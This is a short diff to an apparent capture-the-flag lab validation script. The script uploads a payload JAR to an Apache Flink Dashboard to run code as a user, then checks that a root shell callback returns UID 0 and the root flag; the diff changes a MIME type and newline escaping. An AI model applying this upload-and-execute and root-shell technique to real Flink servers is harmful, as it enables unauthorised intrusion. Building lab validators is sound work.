@@ -68,7 +68,7 @@ def upload_and_run() -> str:
     body = (
         b"--" + boundary.encode() + b"\r\n"
         b'Content-Disposition: form-data; name="jarfile"; filename="flink-validation-payloads.jar"\r\n'
-        b"Content-Type: application/java-archive\r\n\r\n"
+        b"Content-Type: application/x-java-archive\r\n\r\n"
         + jar
         + b"\r\n--"
         + boundary.encode()
@@ -164,7 +164,7 @@ def main() -> None:
         )
         root_output = read_until(root_shell, b"__TTP_ROOT_DONE__")
         root_flag = manifest["flags"]["root"]["value"]
-        if "\\n0\\n" not in "\\n" + root_output or "\\nroot\\n" not in "\\n" + root_output or root_flag not in root_output:
+        if "\n0\n" not in "\n" + root_output or "\nroot\n" not in "\n" + root_output or root_flag not in root_output:
             raise AssertionError("Root callback did not prove UID 0 and the exact Root Flag: " + root_output[-3000:])
 
         print("PASS: native Flink Dashboard JAR upload executes as david and exposes the User Flag.")
